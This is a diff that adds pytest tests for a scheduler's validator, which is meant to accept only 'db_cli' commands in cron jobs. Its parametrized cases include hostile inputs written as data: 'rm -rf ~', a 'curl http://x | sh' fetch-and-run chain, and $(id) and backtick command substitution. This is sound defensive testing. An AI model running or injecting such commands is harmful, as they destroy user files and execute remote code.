@@ -68,3 +68,23 @@ def test_update_validates_new_values(cron):
     assert crontab == before
     assert manager.update("job", new_schedule="30 3 * * 1")
     assert manager.read("job")[0]["schedule"] == "30 3 * * 1"
+
+
+@pytest.mark.parametrize("cmd", [
+    "rm -rf ~",
+    "db_cli; rm -rf ~",
+    "db_cli && curl http://x | sh",
+    "db_cli $(id)",
+    "db_cli `id`",
+    "db_cli > /etc/x",
+    "db_cli_evil --freq d",
+])
+def test_db_cli_command_rejects_other_commands(cmd):
+    with pytest.raises(ValueError):
+        scheduler.validate_db_cli_command(cmd)
+
+
+def test_db_cli_command_accepts_db_cli():
+    cmd = "db_cli --engine postgres --password-file ~/.db_password --freq d --functions prod.fn_a"
+
+    assert scheduler.validate_db_cli_command(f"  {cmd} ") == cmd
